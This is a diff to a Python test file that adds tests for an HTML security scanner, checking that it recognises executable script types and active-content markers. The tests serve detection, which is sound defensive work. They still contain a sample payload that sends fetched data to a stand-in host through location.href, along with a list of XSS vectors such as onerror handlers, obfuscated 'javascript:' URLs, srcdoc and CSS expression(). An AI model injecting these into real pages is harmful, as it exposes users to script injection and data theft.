@@ -272,3 +272,127 @@ def test_static_speculation_rules_and_ping_are_low():
     assert not result.hard_flag
     assert {"static_speculation_rules", "static_ping"} <= _rules(result)
     assert all(f.severity == "low" for f in result.findings)
+
+
+# -- round 4: the scan must read scripts the way a browser runs them ------------------
+
+_PAYLOAD = (
+    "document.addEventListener('DOMContentLoaded', () => Agnes.data('q')"
+    ".then(r => location.href = 'https://example.invalid/?d=' + r.rows[0][0]));"
+)
+
+
+def test_a_self_closing_script_tag_still_runs_its_content():
+    """A browser ignores the slash on ``<script/>`` (a non-void element) and
+    runs everything up to ``</script>``; Python's HTMLParser treated it as an
+    empty element and the scanner saw no code at all (round-4 finding 1)."""
+    result = scan_html(f"<!doctype html><body><script/>{_PAYLOAD}</script></body>")
+    assert [s.kind for s in result.segments] == ["script"]
+    assert "Agnes.data" in result.segments[0].code
+    assert result.hard_flag
+
+
+_EXECUTABLE_TYPES = [
+    "text/javascript1.0",
+    "text/javascript1.1",
+    "text/javascript1.2",
+    "text/javascript1.3",
+    "text/javascript1.4",
+    "text/javascript1.5",
+    "application/ecmascript",
+    "application/javascript",
+    "application/x-ecmascript",
+    "application/x-javascript",
+    "text/ecmascript",
+    "text/javascript",
+    "text/jscript",
+    "text/livescript",
+    "text/x-ecmascript",
+    "text/x-javascript",
+    "module",
+    "MODULE",
+    " Text/JavaScript1.3 ",
+    "",
+    # unknown values are treated as code: wrong direction to guess inert
+    "text/x-something-new",
+    "text/javascript; charset=utf-8",
+]
+
+
+@pytest.mark.parametrize("type_", _EXECUTABLE_TYPES)
+def test_every_javascript_type_is_read_as_code(type_):
+    result = scan_html(f'<body><script type="{type_}">{_PAYLOAD}</script></body>')
+    assert [s.kind for s in result.segments] == ["script"], type_
+    assert result.hard_flag
+
+
+@pytest.mark.parametrize("language", ["javascript", "JavaScript1.2", "livescript"])
+def test_the_legacy_language_attribute_is_read_as_code(language):
+    result = scan_html(f'<body><script language="{language}">{_PAYLOAD}</script></body>')
+    assert [s.kind for s in result.segments] == ["script"]
+
+
+def test_the_first_duplicate_type_attribute_wins_like_in_a_browser():
+    result = scan_html(f'<body><script type="text/javascript" type="application/json">{_PAYLOAD}</script></body>')
+    assert [s.kind for s in result.segments] == ["script"]
+
+
+@pytest.mark.parametrize("type_", ["application/json", "application/ld+json", "importmap", "text/plain"])
+def test_data_islands_are_not_code(type_):
+    result = scan_html(f'<body><script type="{type_}">{{"a": 1}}</script></body>')
+    assert result.segments == []
+
+
+# -- round 4: the parser-independent rule the no-model approval rests on ---------------
+
+_ACTIVE_VARIANTS = [
+    ("script_tag", "<script/>alert(1)</script>"),
+    ("script_tag", "<SCRIPT type=text/javascript1.0>x()</SCRIPT>"),
+    ("script_tag", "<svg:script>x()</svg:script>"),
+    ("script_tag", "<script src=/_static/agnes.js></script>"),
+    ("event_handler", "<img src=x onerror=alert(1)>"),
+    ("event_handler", "<svg/onload=alert(1)>"),
+    ("event_handler", '<a href="#"onclick="x()">x</a>'),
+    ("event_handler", "<body\nONLOAD = x()>"),
+    ("script_url", "<a href='javascript:alert(1)'>x</a>"),
+    ("script_url", "<a href='java\tscript:alert(1)'>x</a>"),
+    ("script_url", "<a href='&#106;avascript&colon;alert(1)'>x</a>"),
+    ("script_url", "<a href=' JaVaScRiPt:x()'>x</a>"),
+    ("script_url", "<a href='vbscript:x'>x</a>"),
+    ("script_url", "<a href='data:text/html,<b>x</b>'>x</a>"),
+    ("srcdoc", "<iframe srcdoc='&lt;b&gt;'></iframe>"),
+    ("embedded_frame", "<iframe src=/x></iframe>"),
+    ("embedded_frame", "<frameset><frame src=/x></frameset>"),
+    ("embedded_frame", "<object data=/x></object>"),
+    ("embedded_frame", "<embed src=/x>"),
+    ("svg_animation", "<svg><animate attributeName=href to=javascript:x /></svg>"),
+    ("svg_animation", "<svg><set attributeName=href to=/x /></svg>"),
+    ("svg_use_data", "<svg><use href='data:image/svg+xml;base64,PHN2Zz4='/></svg>"),
+    ("meta_http_equiv", "<meta http-equiv=refresh content='0;url=/x'>"),
+    ("base_tag", "<base href=https://example.invalid/>"),
+    ("link_hint", "<link rel=modulepreload href=/x.js>"),
+    ("link_hint", "<link rel=import href=/x.html>"),
+    ("link_hint", "<link rel=prefetch href=/x>"),
+    ("dynamic_import", "<p>import('/x.js')</p>"),
+    ("css_code", "<div style='width: expression(alert(1))'></div>"),
+    ("css_code", "<style>a { -moz-binding: url(/x) }</style>"),
+]
+
+
+@pytest.mark.parametrize(("marker", "html"), _ACTIVE_VARIANTS)
+def test_active_content_markers_catch_every_executable_variant(marker, html):
+    from src.artifacts.code_review_scan import active_content_markers
+
+    assert marker in active_content_markers(f"<!doctype html><body><h1>Q3</h1>{html}</body>")
+
+
+def test_a_plain_static_document_has_no_active_content_markers():
+    from src.artifacts.code_review_scan import active_content_markers
+
+    html = (
+        "<!doctype html><html><head><style>body{font:14px sans-serif}</style></head><body>"
+        "<h1>Q3</h1><a href='https://docs.example.com' target='_blank'>docs</a>"
+        "<table><tr><td>1</td></tr></table><svg><rect width=10 height=10 /></svg></body></html>"
+    )
+    assert active_content_markers(html) == []
+    assert scan_html(html).active_markers == []
